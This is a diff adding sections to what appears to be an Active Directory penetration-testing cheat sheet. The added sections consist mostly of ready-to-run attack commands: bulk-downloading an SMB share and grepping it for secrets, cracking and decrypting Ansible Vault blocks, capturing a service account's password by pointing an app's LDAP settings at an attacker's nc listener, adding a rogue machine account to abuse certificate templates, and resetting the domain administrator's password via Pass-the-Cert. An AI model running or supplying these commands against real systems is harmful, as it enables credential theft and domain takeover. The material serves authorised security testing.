@@ -38,6 +38,40 @@ to Domain Admins* and *Shortest Path from Owned Principals*.
 
 ---
 
+## Phase 0.5 — Credential sources beyond the obvious
+
+**Exposed automation code on a share (Ansible/Terraform/Puppet/etc.):**
+secret-encryption in these tools only protects the *value*, not the fact
+that a variable exists and where it's consumed. Pull the whole tree and
+grep for anything password-shaped, including vendor-specific secret
+formats:
+```bash
+smbclient //<IP>/'ShareName' -N -c "prompt OFF; recurse ON; mget *"
+grep -rEi "pass(word)?|secret|vault" .
+```
+**Ansible Vault specifically:** a `!vault |` block in a YAML file keeps
+its original indentation when copy-pasted out — strip it before any vault
+tool will touch it, keeping the `$ANSIBLE_VAULT;...` header and the hex on
+separate lines:
+```bash
+sed -i 's/^[[:space:]]*//' vaultblock.txt
+ansible2john vaultblock.txt > vaultblock.hash
+john --wordlist=rockyou.txt vaultblock.hash        # cracks the Vault password
+ansible-vault decrypt vaultblock.txt                # → the real plaintext secret
+```
+A cracked Vault password is shared by every block from the same source
+file — crack it once, decrypt everything else from that file with it.
+
+**An app that lets you edit its own backend connection settings (LDAP,
+SMTP, webhook URL, etc.) is an SSRF-adjacent credential-capture primitive:**
+repoint the setting at a listener you control, then trigger the app's own
+"test connection" button — it will often hand you its service account's
+password in the clear.
+```bash
+nc -lvnp 389        # or whatever protocol the backend speaks
+# then trigger the app's "test connection" against <attacker_ip>:<port>
+```
+
 ## Phase 1 — No credentials yet (network access only)
 
 ```bash
@@ -72,6 +106,30 @@ certipy find -vulnerable -u user@domain -p pass -dc-ip <DC_IP>
 certipy req  -u user@domain -p pass -ca <CA> -template <VulnTemplate> -upn administrator@domain
 certipy auth -pfx administrator.pfx -dc-ip <DC_IP>    # → NT hash / TGT
 ```
+
+> **Enrollment restricted to `Domain Computers`, not `Authenticated Users`?**
+> Check `ms-DS-MachineAccountQuota` (default 10) — any domain user can add a
+> computer account, which lands in `Domain Computers` automatically and then
+> satisfies the template's enrollment rights:
+> ```bash
+> impacket-addcomputer -computer-name 'EVILPC$' -computer-pass 'Pass123!' -dc-ip <DC_IP> domain/user:pass
+> certipy req -u 'EVILPC$' -p 'Pass123!' -dc-ip <DC_IP> -ca <CA> -template <VulnTemplate> -upn administrator@domain
+> ```
+
+> **PKINIT fails with `KDC_ERR_PADATA_TYPE_NOSUPP`?** Don't keep retrying
+> Kerberos — fall back to **Pass-the-Cert**, which authenticates the same
+> certificate over LDAPS/Schannel (TLS client-cert auth) instead of Kerberos.
+> Certipy has this built in, and it drops into an LDAP shell that can reset a
+> password directly rather than just handing back an NT hash:
+> ```bash
+> certipy auth -pfx administrator.pfx -dc-ip <DC_IP> -ldap-shell
+> # inside the shell:
+> change_password administrator 'NewPassword123!'
+> ```
+> (The standalone [PassTheCert](https://github.com/AlmondOffSec/PassTheCert)
+> tool does the same thing if certipy's built-in shell isn't an option. See
+> [certipy issue #64](https://github.com/ly4k/Certipy/issues/64) for other
+> cases this shows up in, e.g. DC certs with ESC8 but no usable PKINIT path.)
 
 **Delegation:** unconstrained (dump TGTs) · constrained (`getST -impersonate`) ·
 RBCD (write `msDS-AllowedToActOnBehalfOfOtherIdentity`).
